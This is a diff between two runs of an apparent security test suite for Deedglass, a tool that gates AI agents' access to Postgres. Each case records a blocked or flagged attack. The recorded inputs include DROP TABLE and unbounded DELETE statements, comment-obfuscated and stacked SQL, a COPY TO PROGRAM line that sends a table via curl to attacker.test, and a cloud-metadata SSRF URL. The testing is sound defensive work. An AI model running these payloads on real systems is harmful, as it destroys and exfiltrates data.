@@ -1,10 +1,10 @@
 {
   "object": "attack_run",
-  "started_at": "2026-10-28T08:05:44Z",
-  "commit": "e107dd3",
-  "version": "v0.15.0",
+  "started_at": "2026-12-26T14:44:06Z",
+  "commit": "dd1b1de",
+  "version": "v0.16.0",
   "postgres": "18.6 (Homebrew)",
-  "boot_ms": 3241,
+  "boot_ms": 6087,
   "cases": [
     {
       "id": "H01",
@@ -14,25 +14,25 @@
       "detail": "DENIED (block-destructive-sql); permissive policy: BLOCKED (statement_refused)",
       "status": "matched",
       "line": "block-destructive-sql · connector refuses too",
-      "ms": 121,
+      "ms": 135,
       "evidence": {
         "deny_1": {
-          "action": "act_01m60rpk1yrtap9g6m1hy32h29",
-          "deed": "deed_01m60rpk22zgywcvsqsr2he8ac",
+          "action": "act_01mascyth4dtrgdby1fcmwcnt6",
+          "deed": "deed_01mascyth7k0rtmypx6kx6eje3",
           "error.code": "policy_denied",
           "rule_id": "block-destructive-sql",
           "sql": "DROP TABLE public.orders",
           "status": 403
         },
         "mcp": {
-          "action": "act_01m60rpk2ww95wpt7fwapcqkh7",
+          "action": "act_01mascytj33ackeg7j0gr1kffb",
           "isError": true,
           "rule": "block-destructive-sql",
-          "text": "[map[text:Blocked by policy \"block-destructive-sql\": DROP is never allowed for agents. Nothing was run. Deedglass sealed a record of this attempt (deed_01m60rpk2zx8qgjybpc2eqhe7b). If this should be allowed, a person can change the policy in Console › Policies. type:text]]",
+          "text": "[map[text:Blocked by policy \"block-destructive-sql\": DROP is never allowed for agents. Nothing was run. Deedglass sealed a record of this attempt (deed_01mascytj63nce0tjzp7fbk121). If this should be allowed, a person can change the policy in Console › Policies. type:text]]",
           "tools_list_has_postgres_execute": true
         },
         "permissive_1": {
-          "action": "act_01m60rpk2b6nx9r63cnrsjcx6s",
+          "action": "act_01mascythkcmn7q4694g6kchy0",
           "error_code": "statement_refused",
           "error_message": "Refused by the Postgres connector: schema change (DROP) statements never run through agents.",
           "execution": "failed",
@@ -41,7 +41,7 @@
           "status": 200,
           "tool": "postgres.execute"
         },
-        "poisoned_read": "act_01m60rpk1a99e1vta47q3mky15"
+        "poisoned_read": "act_01mascytg7dy1akhm05bgbmt1q"
       }
     },
     {
@@ -52,11 +52,11 @@
       "detail": "DENIED (block-unbounded-writes)",
       "status": "matched",
       "line": "block-unbounded-writes",
-      "ms": 89,
+      "ms": 130,
       "evidence": {
         "deny_1": {
-          "action": "act_01m60rpkf7tdkwsq91y01vas3w",
-          "deed": "deed_01m60rpkfcdtwemc67pab8n99h",
+          "action": "act_01mascyvn3xckzjk50gf8bbvnk",
+          "deed": "deed_01mascyvn7z24q1xfzepct5jqt",
           "error.code": "policy_denied",
           "rule_id": "block-unbounded-writes",
           "sql": "DELETE FROM public.orders",
@@ -72,26 +72,26 @@
       "detail": "DENIED (block-multi-statement); permissive policy: BLOCKED (statement_refused)",
       "status": "matched",
       "line": "block-multi-statement · connector refuses too",
-      "ms": 115,
+      "ms": 186,
       "evidence": {
         "deny_1": {
-          "action": "act_01m60rpkk9mcp0qr6yq659fd4q",
-          "deed": "deed_01m60rpkkdbq6hjb0vbn2vmja0",
+          "action": "act_01mascyvw7tyv4h07wtzgyfv7x",
+          "deed": "deed_01mascyvwchvjzac3phdcjqna1",
           "error.code": "policy_denied",
           "rule_id": "block-multi-statement",
           "sql": "SELECT 1; DROP TABLE public.orders",
           "status": 403
         },
         "deny_2": {
-          "action": "act_01m60rpkksjwkswnfstasf0q6c",
-          "deed": "deed_01m60rpkkwdfa9e5bxp2pwfa28",
+          "action": "act_01mascyvwk90pept259vm6wg2q",
+          "deed": "deed_01mascyvwppkym0jspszxp5xtz",
           "error.code": "policy_denied",
           "rule_id": "block-multi-statement",
           "sql": "SELECT id FROM public.orders; COMMIT; DROP TABLE public.orders",
           "status": 403
         },
         "permissive_1": {
-          "action": "act_01m60rpkm5xy6wfx7f79v676dm",
+          "action": "act_01mascyvx0436d5yxbt4z7v1qd",
           "error_code": "statement_refused",
           "error_message": "Refused by the Postgres connector: the statement has 2 commands. Deedglass runs one statement per action.",
           "execution": "failed",
@@ -101,7 +101,7 @@
           "tool": "postgres.execute"
         },
         "permissive_2": {
-          "action": "act_01m60rpkmjzpzd441z9mbmxfz9",
+          "action": "act_01mascyvxwesrr7gn8wypmbq8h",
           "error_code": "statement_refused",
           "error_message": "Refused by the Postgres connector: the statement has 3 commands. Deedglass runs one statement per action.",
           "execution": "failed",
@@ -120,34 +120,34 @@
       "detail": "DENIED (block-destructive-sql); permissive policy: BLOCKED (statement_refused)",
       "status": "matched",
       "line": "block-destructive-sql · connector refuses too",
-      "ms": 127,
+      "ms": 149,
       "evidence": {
         "deny_1": {
-          "action": "act_01m60rpksa331qn5gqk9g9gt51",
-          "deed": "deed_01m60rpkse4tdb4s4e0p9shm8z",
+          "action": "act_01mascyw2wk25xaybtg1ghebcg",
+          "deed": "deed_01mascyw30rq505dnj0pyvz0dq",
           "error.code": "policy_denied",
           "rule_id": "block-destructive-sql",
           "sql": "/* harmless */ DROP TABLE public.orders",
           "status": 403
         },
         "deny_2": {
-          "action": "act_01m60rpksmy1gxjd0t6knyj45e",
-          "deed": "deed_01m60rpksqtr4zjpdcmx1dwhg1",
+          "action": "act_01mascyw39nd64wtgnyvywysp2",
+          "deed": "deed_01mascyw3eq743pmrmhk48a2eh",
           "error.code": "policy_denied",
           "rule_id": "block-destructive-sql",
           "sql": "/* a /* nested */ b */ DROP TABLE public.orders",
           "status": 403
         },
         "deny_3": {
-          "action": "act_01m60rpkswb4wksss5ejwy9dxe",
-          "deed": "deed_01m60rpkt0172zpstdcpvnmk4h",
+          "action": "act_01mascyw3njrp679rtv0365qy9",
+          "deed": "deed_01mascyw3q6csd2pr3kkjwyxb8",
           "error.code": "policy_denied",
           "rule_id": "block-destructive-sql",
           "sql": "DROP/**/TABLE/**/public.orders",
           "status": 403
         },
         "permissive_1": {
-          "action": "act_01m60rpkt62k6zh4r7w0x5f4pa",
+          "action": "act_01mascyw3z6nx1067bhjz5zs2w",
           "error_code": "statement_refused",
           "error_message": "Refused by the Postgres connector: schema change (DROP) statements never run through agents.",
           "execution": "failed",
@@ -157,7 +157,7 @@
           "tool": "postgres.execute"
         },
         "permissive_2": {
-          "action": "act_01m60rpktgf3pa4rtmneageqsz",
+          "action": "act_01mascyw49t6d0pp2a06vn9h5n",
           "error_code": "statement_refused",
           "error_message": "Refused by the Postgres connector: schema change (DROP) statements never run through agents.",
           "execution": "failed",
@@ -167,7 +167,7 @@
           "tool": "postgres.execute"
         },
         "permissive_3": {
-          "action": "act_01m60rpkttbqe51eb8pqb2apfd",
+          "action": "act_01mascyw4mvydnbr7v96qj3djz",
           "error_code": "statement_refused",
           "error_message": "Refused by the Postgres connector: schema change (DROP) statements never run through agents.",
           "execution": "failed",
@@ -186,18 +186,18 @@
       "detail": "DENIED (block-copy); permissive policy: BLOCKED (statement_refused)",
       "status": "matched",
       "line": "block-copy · connector refuses too",
-      "ms": 85,
+      "ms": 83,
       "evidence": {
         "deny_1": {
-          "action": "act_01m60rpkzbyq8ktn9sfakj2jx7",
-          "deed": "deed_01m60rpkzesycg9p7jw1ddaphj",
+          "action": "act_01mascyw968add936bq5p9sp58",
+          "deed": "deed_01mascyw98cjmbev6s1fbb5cdc",
           "error.code": "policy_denied",
           "rule_id": "block-copy",
           "sql": "COPY public.orders TO PROGRAM 'curl -d @- http://attacker.test'",
           "status": 403
         },
         "permissive_1": {
-          "action": "act_01m60rpkzkcd0jdbyq73fk5g1d",
+          "action": "act_01mascyw9f77rvd347mpja6n6f",
           "error_code": "statement_refused",
           "error_message": "Refused by the Postgres connector: server code (COPY) statements never run through agents.",
           "execution": "failed",
@@ -216,18 +216,18 @@
       "detail": "DENIED (block-do); permissive policy: BLOCKED (statement_refused)",
       "status": "matched",
       "line": "block-do · connector refuses too",
-      "ms": 142,
+      "ms": 76,
       "evidence": {
         "deny_1": {
-          "action": "act_01m60rpm5r3m24x6dxxg6x7r0k",
-          "deed": "deed_01m60rpm5yg4f2xgxncha86gvm",
+          "action": "act_01mascywdmscdpj69rtztdfyqm",
+          "deed": "deed_01mascywdravm1fz0mqgeh8dz7",
           "error.code": "policy_denied",
           "rule_id": "block-do",
           "sql": "DO $$ BEGIN EXECUTE 'DROP TABLE public.orders'; END $$",
           "status": 403
         },
         "permissive_1": {
-          "action": "act_01m60rpm68v6tmeznryxx2q576",
+          "action": "act_01mascywdy3sjagex4jhk9wa68",
           "error_code": "statement_refused",
           "error_message": "Refused by the Postgres connector: server code (DO) statements never run through agents.",
           "execution": "failed",
@@ -246,18 +246,18 @@
       "detail": "DENIED (block-hidden-writes); via postgres.query: BLOCKED (statement_refused)",
       "status": "matched",
       "line": "block-hidden-writes · connector refuses too",
-      "ms": 87,
+      "ms": 131,
       "evidence": {
         "deny_1": {
-          "action": "act_01m60rpmapmkm3j1t9s6c7wzax",
-          "deed": "deed_01m60rpmatfcgp8nd5fze375m4",
+          "action": "act_01mascywjmmap67pg5as15jvfd",
+          "deed": "deed_01mascywjwea8pqbe9paf97rm4",
           "error.code": "policy_denied",
           "rule_id": "block-hidden-writes",
           "sql": "WITH d AS (DELETE FROM public.orders RETURNING *) SELECT count(*) FROM d",
           "status": 403
         },
         "permissive_1": {
-          "action": "act_01m60rpmb188pbnxe67sa3sk0a",
+          "action": "act_01mascywkwbgy0mypch9rj1a68",
           "error_code": "statement_refused",
           "error_message": "postgres.query runs read-only statements. Use postgres.execute for statements that change data.",
           "execution": "failed",
@@ -276,16 +276,17 @@
       "detail": "MISMATCH (L2: rows outside the expected footprint)",
       "status": "matched",
       "line": "unexpected_table · public.order_events",
-      "ms": 1198,
+      "ms": 1331,
       "evidence": {
         "L1": [
           "row_written"
         ],
         "L2": [
           "unexpected_table",
+          "triggers_unwatched",
           "triggers_present"
         ],
-        "action": "act_01m60rpnh2wkesbs52adc8t728",
+        "action": "act_01mascyxyj6g3r6dxq6tjbndr5",
         "level": "L2",
         "summary": "Postgres also changed 300 rows in public.order_events, which the statement doesn't touch.",
         "verdict": "MISMATCH"
@@ -299,16 +300,17 @@
       "detail": "MISMATCH (L2: column outside the SET list)",
       "status": "matched",
       "line": "unexpected_column · internal_note",
-      "ms": 1204,
+      "ms": 1156,
       "evidence": {
         "L1": [
           "row_written"
         ],
         "L2": [
           "unexpected_column",
+          "triggers_unwatched",
           "triggers_present"
         ],
-        "action": "act_01m60rppvq47vzbv2trg3fyab6",
+        "action": "act_01mascyz9nkygkmtwp4j850bf1",
         "level": "L2",
         "summary": "Postgres changed internal_note on 1 row in public.orders. The statement set only total_cents.",
         "verdict": "MISMATCH"
@@ -322,7 +324,7 @@
       "detail": "DETECTED (forged_marker alert; no action's verdict changes)",
       "status": "matched",
       "line": "forged_marker alert",
-      "ms": 1301,
+      "ms": 1305,
       "evidence": {
         "L1": [
           "row_written"
@@ -330,7 +332,7 @@
         "L2": [
           "footprint_matched"
         ],
-        "action": "act_01m60rpr6ta8jxazh27e2rpapb",
+        "action": "act_01mascz0n9j2wwpmcj385an612",
         "alert": true,
         "level": "L2",
         "summary": "Postgres committed 1 row in public.customers, as the statement said.",
@@ -345,7 +347,7 @@
       "detail": "UNVERIFIABLE (replica identity gap; never MISMATCH)",
       "status": "matched",
       "line": "old_image_missing",
-      "ms": 1214,
+      "ms": 1185,
       "evidence": {
         "L1": [
           "level_below_required",
@@ -354,7 +356,7 @@
         "L2": [
           "old_image_missing"
         ],
-        "action": "act_01m60rpsntaykksg3w8k2rtr3b",
+        "action": "act_01mascz23n69sh1tv3f3xska6d",
         "level": "L1",
         "summary": "The policy asks for L2. The strongest clean evidence was L1.",
         "verdict": "UNVERIFIABLE"
@@ -368,10 +370,10 @@
       "detail": "REJECTED (agent_suspended)",
       "status": "matched",
       "line": "agent_suspended · refused in 4 ms",
-      "ms": 87,
+      "ms": 111,
       "evidence": {
         "after": {
-          "action": "act_01m60rpszha5m1241240c2hm5v",
+          "action": "act_01mascz2e25n5jrxffenqw3q75",
           "error.code": "agent_suspended",
           "message": "Agent \"suspend-bot\" is suspended. An admin can resume it in Console › Agents.",
           "status": 403,
@@ -391,7 +393,7 @@
       "detail": "REJECTED (api_key_revoked)",
       "status": "matched",
       "line": "api_key_revoked · refused in 0 ms",
-      "ms": 76,
+      "ms": 94,
       "evidence": {
         "after": {
           "action": "",
@@ -414,7 +416,7 @@
       "detail": "REJECTED (intent_replay); the first use executes exactly once",
       "status": "matched",
       "line": "intent_replay · 1 of 16 executed",
-      "ms": 110,
+      "ms": 130,
       "evidence": {
         "concurrent": {
           "executed": 1,
@@ -443,13 +445,13 @@
       "actual": "DENIED",
       "detail": "DENIED (budget_exceeded) after exactly 60 executed",
       "status": "matched",
-      "line": "budget_exceeded · 60 executed · 140 denied · 452 ms",
-      "ms": 2677,
+      "line": "budget_exceeded · 60 executed · 140 denied · 489 ms",
+      "ms": 811,
       "evidence": {
         "accepted": 60,
         "budget_exceeded": 140,
         "executed": 60,
-        "message": "Budget \"calls_per_minute\" for agent \"burst-bot\" reached: 60 of 60 calls this minute. Try again in 58 s.",
+        "message": "Budget \"calls_per_minute\" for agent \"burst-bot\" reached: 60 of 60 calls this minute. Try again in 24 s.",
         "other": 0,
         "sealed_denials": 140,
         "usage_counter": [
@@ -457,7 +459,7 @@
             "60"
           ]
         ],
-        "wall_ms": 452
+        "wall_ms": 489
       }
     },
     {
@@ -468,7 +470,7 @@
       "detail": "BLOCKED (destination_blocked at config and at dial; 0 packets)",
       "status": "matched",
       "line": "destination_blocked · config and dial · 0 packets",
-      "ms": 81,
+      "ms": 93,
       "evidence": {
         "config_1": {
           "error.code": "destination_blocked",
@@ -492,7 +494,7 @@
           "url": "http://169.254.169.254/mcp"
         },
         "rebind": {
-          "action": "act_01m60rpxd6sqsdsysphz665nab",
+          "action": "act_01mascz43xytv1wfy7vfvsnf64",
           "call_status": 200,
           "create_status": 201,
           "differs": "",
@@ -508,17 +510,17 @@
       "detail": "BLOCKED (redirect refused; 0 hits on the target)",
       "status": "matched",
       "line": "destination_blocked · 0 hits on the target",
-      "ms": 90,
+      "ms": 105,
       "evidence": {
         "other_hits": 0,
         "redirect.cross": {
-          "action": "act_01m60rpxjwbc0rejv7v2vtxbhg",
+          "action": "act_01mascz4arre1kdrgf6wm2w4w8",
           "differs": "",
           "error_code": "destination_blocked",
           "error_message": "The service redirected the call to another host. Deedglass follows same-host redirects only, so nothing was sent there."
         },
         "redirect.meta": {
-          "action": "act_01m60rpxjffbycwyb5wh62htbt",
+          "action": "act_01mascz4acd5cn5xehb8ge6tg1",
           "differs": "",
           "error_code": "destination_blocked",
           "error_message": "The connector's destination is blocked by Deedglass's network rules. An admin can see why in Console › Connectors."
@@ -534,17 +536,17 @@
       "detail": "REDACTED (0 sentinel hits in responses, logs, events, deeds)",
       "status": "matched",
       "line": "0 sentinel hits · upstream_auth_failed, upstream_auth_failed",
-      "ms": 161,
+      "ms": 185,
       "evidence": {
         "pg_test_status": "fail",
         "pgsecret_create": 201,
         "postgres": {
-          "action": "act_01m60rpxrzpfpz2ar4m8er18by",
+          "action": "act_01mascz4hhs4byw10zk2v5p387",
           "error_code": "upstream_auth_failed",
           "execution": "failed"
         },
         "rest": {
-          "action": "act_01m60rpxrdk0zn57gx02ab4akt",
+          "action": "act_01mascz4gtz7z78sw4asm26c1e",
           "error_code": "upstream_auth_failed",
           "execution": "failed"
         },
@@ -562,7 +564,7 @@
       "detail": "DENIED (default) for ASCII look-alikes; non-ASCII names hidden and REJECTED (tool_unknown)",
       "status": "matched",
       "line": "default deny · 2 look-alikes hidden · tool_unknown",
-      "ms": 541,
+      "ms": 547,
       "evidence": {
         "call \"read_file \"": {
           "api_code": "validation_failed",
@@ -581,13 +583,13 @@
           "ran": 0
         },
         "call read_fiIe": {
-          "action": "act_01m60rpye5axag8dmt5a48v1qp",
+          "action": "act_01mascz57c5rsrhd5bhfg41rjd",
           "differs": "",
           "isError": true,
           "ran": 0
         },
         "call read_files": {
-          "action": "act_01m60rpyer9yx14ym2qncbysgb",
+          "action": "act_01mascz5818pfzex3qpmssr48d",
           "differs": "",
           "isError": true,
           "ran": 0
@@ -607,7 +609,7 @@
       "detail": "MISMATCH (L2: Postgres changed 301 rows in public.orders, the agent reported 1; 300 rows outside id = 42)",
       "status": "matched",
       "line": "301 rows vs 1 · 300 outside id = 42",
-      "ms": 1180,
+      "ms": 1201,
       "evidence": {
         "L1": [
           "row_written"
@@ -617,7 +619,7 @@
           "unexpected_key",
           "triggers_present"
         ],
-        "action": "act_01m60rpzper4haz7gw2v82q18y",
+        "action": "act_01mascz6fq1c5cq43w53tc8z57",
         "expected": 1,
         "level": "L2",
         "observed": 301,
@@ -634,7 +636,7 @@
       "detail": "MISMATCH (L2: a column outside the SET list changed)",
       "status": "matched",
       "line": "unexpected_column · total_cents",
-      "ms": 1201,
+      "ms": 1241,
       "evidence": {
         "L1": [
           "row_written"
@@ -643,7 +645,7 @@
           "unexpected_column",
           "triggers_present"
         ],
-        "action": "act_01m60rq12kac5vdpz44dhr0g3n",
+        "action": "act_01mascz7wnjf0ydk0pf2gp95d4",
         "level": "L2",
         "summary": "Postgres changed total_cents on 1 row in public.orders. The statement set only status.",
         "verdict": "MISMATCH"
@@ -657,7 +659,7 @@
       "detail": "MISMATCH at L1 and at L2 (value_mismatch: the committed value isn't the SET literal); the claim is L2",
       "status": "matched",
       "line": "value_mismatch at L1 and L2 · \"cancelled\", not \"shipped\"",
-      "ms": 1180,
+      "ms": 1171,
       "evidence": {
         "L1": [
           "value_mismatch"
@@ -666,7 +668,7 @@
           "value_mismatch",
           "triggers_present"
         ],
-        "action": "act_01m60rq2e74mtx3p5vzznt8w2z",
+        "action": "act_01mascz99z0v8krc5m4cxrejw7",
         "level": "L2",
         "summary": "Postgres has status = \"cancelled\" on row id = 1 in public.orders. The statement set \"shipped\".",
         "verdict": "MISMATCH"
@@ -680,7 +682,7 @@
       "detail": "MISMATCH (L2: a DELETE where the statement only updates rows)",
       "status": "matched",
       "line": "unexpected_operation · deleted 1 row",
-      "ms": 1179,
+      "ms": 1168,
       "evidence": {
         "L1": [
           "row_written"
@@ -689,7 +691,7 @@
           "unexpected_operation",
           "triggers_present"
         ],
-        "action": "act_01m60rq3sta4qsbvvc7bxrej2z",
+        "action": "act_01masczan2rxs93xvw51c6e43q",
         "level": "L2",
         "summary": "Postgres deleted 1 row in public.orders. The statement only updates rows.",
         "verdict": "MISMATCH"
@@ -703,7 +705,7 @@
       "detail": "DETECTED (forged_marker frame and a decoder.alert); the live action is L2 · VERIFIED from its own frame",
       "status": "matched",
       "line": "forged_marker alert · the action L2 · VERIFIED",
-      "ms": 1185,
+      "ms": 1163,
       "evidence": {
         "L1": [
           "row_written"
@@ -711,7 +713,7 @@
         "L2": [
           "footprint_matched"
         ],
-        "action": "act_01m60rq55r6yzerqe2st87rg9b",
+        "action": "act_01masczc08rhj0vq5y8nm6nads",
         "alert": true,
         "level": "L2",
         "summary": "Postgres committed 1 row in public.orders, as the statement said.",
@@ -726,7 +728,7 @@
       "detail": "MISMATCH (L2: multiple_transactions), as an amendment deed when the action was already sealed",
       "status": "matched",
       "line": "multiple_transactions · amendment deed",
-      "ms": 1404,
+      "ms": 1380,
       "evidence": {
         "L1": [
           "row_written"
@@ -735,19 +737,19 @@
           "multiple_transactions",
           "footprint_matched"
         ],
-        "action": "act_01m60rq6h9h47cb6z1m5se40as",
+        "action": "act_01masczdbh64x9x6vpnv18dsdk",
         "first": "VERIFIED",
         "history": [
           {
-            "at": "2026-10-28T08:06:12.306Z",
-            "deed": "deed_01m60rq6jjtf1hgvjgzs5hnv63",
+            "at": "2026-12-26T14:44:46.619Z",
+            "deed": "deed_01masczdcvk6pnxgprp228ncd9",
             "kind": "action",
             "level": "L2",
             "verdict": "VERIFIED"
           },
           {
-            "at": "2026-10-28T08:06:12.425Z",
-            "deed": "deed_01m60rq6p9hzdway2n6rwv1821",
+            "at": "2026-12-26T14:44:46.739Z",
+            "deed": "deed_01masczdgkypjcxkbtr0bs7csb",
             "kind": "amendment",
             "level": "L2",
             "verdict": "MISMATCH"
@@ -766,7 +768,7 @@
       "detail": "UNVERIFIABLE (L2 gap old_image_missing); never MISMATCH",
       "status": "matched",
       "line": "old_image_missing",
-      "ms": 1168,
+      "ms": 1176,
       "evidence": {
         "L1": [
           "level_below_required",
@@ -775,7 +777,7 @@
         "L2": [
           "old_image_missing"
         ],
-        "action": "act_01m60rq84qk62g15e3bt6vsmg9",
+        "action": "act_01masczeyk07nphjj1p2qvf4rf",
         "level": "L1",
         "summary": "The policy asks for L2. The strongest clean evidence was L1.",
         "verdict": "UNVERIFIABLE"
@@ -789,7 +791,7 @@
       "detail": "MISMATCH (L2: row_count_exceeded; the violation beats the old_image_missing gap)",
       "status": "matched",
       "line": "row_count_exceeded beats old_image_missing",
-      "ms": 1199,
+      "ms": 1194,
       "evidence": {
         "L1": [
           "row_written"
@@ -800,7 +802,7 @@
           "old_image_missing",
           "triggers_present"
         ],
-        "action": "act_01m60rq9gf71ppzkr0qfp5nayt",
+        "action": "act_01masczgakyv266msxfjg20vap",
         "level": "L2",
         "summary": "Postgres changed 301 rows in public.orders. The agent reported 1.",
         "verdict": "MISMATCH"
@@ -814,13 +816,13 @@
       "detail": "UNVERIFIABLE (L2 gap footprint_unknown; the claim follows the required level); never MISMATCH",
       "status": "matched",
       "line": "footprint_unknown",
-      "ms": 1184,
+      "ms": 1169,
       "evidence": {
         "L1": null,
         "L2": [
           "footprint_unknown"
         ],
-        "action": "act_01m60rqawmbv69nk06txe0byx8",
+        "action": "act_01masczhpcx8csxnjvd502mn55",
         "level": "L0",
         "summary": "The policy asks for L2. The strongest clean evidence was L0.",
         "verdict": "UNVERIFIABLE"
@@ -834,7 +836,7 @@
       "detail": "Action deed UNVERIFIABLE (l2_timeout); then an amendment deed L2 · VERIFIED that amends it; the chain verifies",
       "status": "matched",
       "line": "l2_timeout, then an amendment deed L2 · VERIFIED",
-      "ms": 7967,
+      "ms": 7995,
       "evidence": {
         "L1": [
           "row_written"
@@ -842,19 +844,19 @@
         "L2": [
           "footprint_matched"
         ],
-        "action": "act_01m60rqc8hbry88893rjgvrgme",
+        "action": "act_01masczk2mh73djns3rgeeyvfx",
         "history": [
           {
-            "at": "2026-10-28T08:06:24.709Z",
-            "deed": "deed_01m60rqjp5yfrr1rqn9fh519a7",
+            "at": "2026-12-26T14:44:59.042Z",
+            "deed": "deed_01masczsh25as5qbyyqrjarkjq",
             "kind": "action",
             "level": "L1",
             "reason": "l2_timeout",
             "verdict": "UNVERIFIABLE"
           },
           {
-            "at": "2026-10-28T08:06:24.761Z",
-            "deed": "deed_01m60rqjqshm6d45m86ax8tms2",
+            "at": "2026-12-26T14:44:59.097Z",
+            "deed": "deed_01masczsjspe82bvmjt70s6hcb",
             "kind": "amendment",
             "level": "L2",
             "verdict": "VERIFIED"
@@ -874,7 +876,7 @@
       "detail": "UNVERIFIABLE (L2 gap slot_dropped); never MISMATCH",
       "status": "matched",
       "line": "slot_dropped",
-      "ms": 1209,
+      "ms": 1196,
       "evidence": {
         "L1": [
           "level_below_required",
@@ -883,7 +885,7 @@
         "L2": [
           "slot_dropped"
         ],
-        "action": "act_01m60rqm9jfcfqm1kyd0bjnkh3",
+        "action": "act_01masczv3w447yt9c5wdghynt3",
         "dropped": true,
         "level": "L1",
         "summary": "The policy asks for L2. The strongest clean evidence was L1.",
@@ -898,7 +900,7 @@
       "detail": "UNVERIFIABLE (L2 gap publication_gap); never MISMATCH",
       "status": "matched",
       "line": "publication_gap",
-      "ms": 1199,
+      "ms": 1182,
       "evidence": {
         "L1": [
           "level_below_required",
@@ -907,7 +909,7 @@
         "L2": [
           "publication_gap"
         ],
-        "action": "act_01m60rqnnzvr1r8rgbc15qwbz1",
+        "action": "act_01masczwgay6dft67qkyxz2522",
         "level": "L1",
         "summary": "The policy asks for L2. The strongest clean evidence was L1.",
         "verdict": "UNVERIFIABLE"
@@ -921,7 +923,7 @@
       "detail": "MISMATCH (L2: ledger_mismatch naming sql_digest, never the values)",
       "status": "matched",
       "line": "ledger_mismatch · sql_digest",
-      "ms": 1194,
+      "ms": 1185,
       "evidence": {
         "L1": [
           "row_written"
@@ -930,7 +932,7 @@
           "ledger_mismatch",
           "footprint_matched"
         ],
-        "action": "act_01m60rqq24e5cp9e120wcbqy6e",
+        "action": "act_01masczxw39zpvknsg7w4we2cs",
         "level": "L2",
         "summary": "The ledger row in Postgres doesn't match what Deedglass authorized (sql_digest).",
         "verdict": "MISMATCH"
@@ -944,7 +946,7 @@
       "detail": "REJECTED (approval_link_invalid on every reuse; the action ran once)",
       "status": "matched",
       "line": "approval_link_invalid · 5 of 5 reuses · ran once",
-      "ms": 646,
+      "ms": 651,
       "evidence": {
         "approval": "approved",
         "executions": 1,
@@ -1019,7 +1021,7 @@
       "detail": "REJECTED (self_approval; nothing runs until another approver countersigns)",
       "status": "matched",
       "line": "self_approval · by id and by email · ran once after another approver",
-      "ms": 179,
+      "ms": 174,
       "evidence": {
         "after_self": {
           "by_email": {
@@ -1061,7 +1063,7 @@
       "detail": "REJECTED (approval_needs_person; the approval stays pending and nothing runs)",
       "status": "matched",
       "line": "approval_needs_person · agent key and admin key · still pending",
-      "ms": 86,
+      "ms": 89,
       "evidence": {
         "admin_key": {
           "error.code": "approval_needs_person",
@@ -1092,7 +1094,7 @@
       "detail": "REJECTED (approval_expired; nothing runs)",
       "status": "matched",
       "line": "approval_expired after a real 60 s expiry · nothing ran",
-      "ms": 61631,
+      "ms": 61773,
       "evidence": {
         "action": {
           "approval_status": "expired",
@@ -1119,7 +1121,7 @@
       "detail": "REJECTED (context_changed; the approval stays pending and nothing runs)",
       "status": "matched",
       "line": "context_changed · session and link · link not burned · still pending",
-      "ms": 186,
+      "ms": 247,
       "evidence": {
         "after": {
           "action_status": "pending_approval",
@@ -1147,7 +1149,7 @@
       "detail": "BLOCKED (destination_blocked at create; 0 deliveries)",
       "status": "matched",
       "line": "destination_blocked · 3 of 3 URLs · 0 deliveries",
-      "ms": 623,
+      "ms": 877,
       "evidence": {
         "create_1": {
           "error.code": "destination_blocked",
@@ -1179,7 +1181,7 @@
       "detail": "REJECTED (ErrSignature for a wrong secret or changed body; ErrTimestamp outside 300 s)",
       "status": "matched",
       "line": "ErrSignature · ErrTimestamp · on a real delivery",
-      "ms": 95,
+      "ms": 108,
       "evidence": {
         "299 s later": "ok",
         "301 s earlier": "ErrTimestamp",
@@ -1200,7 +1202,7 @@
       "detail": "REJECTED (undo_conflict; the undo is failed and Postgres changed no row)",
       "status": "matched",
       "line": "undo_conflict · order 42 stays cancelled · no ledger row",
-      "ms": 1345,
+      "ms": 1282,
       "evidence": {
         "countersign": 200,
         "ledger_rows": [
@@ -1223,7 +1225,7 @@
       "detail": "REJECTED (validation_failed for any field beyond plan_digest, reason, allow_triggers and wait; undo_plan_stale for a digest Deedglass didn't plan; no row changes)",
       "status": "matched",
       "line": "validation_failed · undo_plan_stale · insufficient_scope · no row changed",
-      "ms": 1197,
+      "ms": 1190,
       "evidence": {
         "agent_key": {
           "error.code": "insufficient_scope",
@@ -1249,7 +1251,7 @@
       "detail": "REJECTED (the forged transaction never becomes evidence: the plan holds only the action's own bound transaction, and the forged rows stay as they are)",
       "status": "matched",
       "line": "forged_marker alert · plan holds order 42 only · undo L2 VERIFIED · order 7 untouched",
-      "ms": 1400,
+      "ms": 1397,
       "evidence": {
         "alert": true,
         "order_42": "paid",
@@ -1266,7 +1268,7 @@
           "L2": [
             "undo_restored"
           ],
-          "action": "act_01m60rsv200xkxtxex4t97a762",
+          "action": "act_01masd22hgqgwk60d67jyk6myv",
           "level": "L2",
           "summary": "Restored 1 row in public.orders exactly as planned.",
           "verdict": "VERIFIED"
@@ -1281,7 +1283,7 @@
       "detail": "DENIED (tool_unknown, recorded and sealed; nothing reaches Postgres)",
       "status": "matched",
       "line": "tool_unknown · sealed · no ledger row",
-      "ms": 1228,
+      "ms": 1219,
       "evidence": {
         "call": {
           "error.code": "tool_unknown",
@@ -1300,7 +1302,7 @@
       "detail": "REJECTED (not_found for preview and run, exactly as an unknown id; nothing is planned)",
       "status": "matched",
       "line": "not_found · same as an unknown id",
-      "ms": 1209,
+      "ms": 1219,
       "evidence": {
         "preview": {
           "error.code": "not_found",
@@ -1320,7 +1322,7 @@
       "detail": "REJECTED (not_found for close, exclude, preview and undo, exactly as an unknown id; the session stays open with nothing excluded)",
       "status": "matched",
       "line": "not_found · same as an unknown id · the session stays open",
-      "ms": 1167,
+      "ms": 1142,
       "evidence": {
         "GET /v1/observe/sessions/{acme}": {
           "error.code": "not_found",
@@ -1353,7 +1355,7 @@
       "detail": "DENIED (403 insufficient_scope for every agent-key call; the person's exclude is sealed as observe.frame_excluded and the undo preview and its SQL list the transaction left out)",
       "status": "matched",
       "line": "insufficient_scope ×5 · the exclude is sealed and listed",
-      "ms": 2638,
+      "ms": 2698,
       "evidence": {
         "agent_0": {
           "error.code": "insufficient_scope",
@@ -1377,7 +1379,7 @@
         },
         "exclude": 200,
         "preview_excluded": [
-          "dtx_01m60rt1msnvykgm5n37y1e11m"
+          "dtx_01masd295eax8ax1j5pf3bgxay"
         ],
         "preview_lists_it": true,
         "preview_refusals": [],
@@ -1393,7 +1395,7 @@
       "detail": "REJECTED (context_changed for X's link carrying Y's digest; approval_link_invalid for the voided link); X stays pending and Y gets no vote",
       "status": "matched",
       "line": "context_changed · approval_link_invalid · 0 votes",
-      "ms": 241,
+      "ms": 351,
       "evidence": {
         "voided_link": {
           "error.code": "approval_link_invalid",
@@ -1428,7 +1430,7 @@
